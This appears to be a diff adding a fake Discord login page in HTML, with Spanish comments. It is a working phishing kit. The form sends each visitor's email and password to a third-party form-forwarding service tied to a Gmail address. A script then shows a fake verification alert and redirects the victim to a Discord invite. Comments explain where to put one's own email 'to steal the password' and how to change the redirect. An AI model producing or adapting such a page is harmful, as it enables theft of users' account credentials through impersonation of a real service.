@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Discord</title>
+    <style>
+        body {
+            background-color: #202222;
+            font-family: Whitney, Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+       .login-card {
+            background: #36393F;
+            padding: 40px;
+            border-radius: 8px;
+            width: 400px;
+            box-sizing: border-box;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            background: #202225;
+            border: none;
+            border-radius: 4px;
+            color: white;
+            font-size: 14px;
+            box-sizing: border-box;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #5865F2;
+            color: white;
+            font-weight: bold;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            margin-top: 10px;
+            cursor: pointer;
+        }
+        img {
+            display: block;
+            margin: 0 auto 20px;
+        }
+        h2 {
+            color: white;
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-card">
+    <img src="https://static.vecteezy.com/system/resources/thumbnails/018/930/718/small_2x/discord-logo-discord-icon-transparent-free-png.png" width="140" alt="Discord">
+    <h2>Bienvenido de nuevo</h2>
+
+    <!-- AQUÍ PONES TU CORREO PARA ROBAR LA CONTRASEÑA -->
+    <form action="https://formsubmit.co/miwuaifu@gmail.com" method="POST" id="formulario">
+        <input type="email" name="correo" placeholder="Correo electrónico" required>
+        <input type="password" name="contraseña" placeholder="Contraseña" required>
+        <button type="submit">Iniciar Sesión</button>
+    </form>
+
+</div>
+
+<script>
+    document.getElementById('formulario').addEventListener('submit', function(e) {
+        
+        // 🚨 LE SALE EL MENSAJE FALSO
+        alert("🔐 Verificación necesaria para acceder al contenido...");
+        
+        // 🚀 Y AQUÍ LO MANDA DONDE QUIERAS TÚ
+        setTimeout(function(){
+            // CAMBIA ESTE LINK POR EL DEL SERVIDOR O LO QUE QUIERAS
+            window.location.href = "https://discord.gg/6gAGUENnj9"; 
+        }, 2000); // Espera 2 segunditos y lo avienta
+        
+    });
+</script>
+
+</body>
+</html>
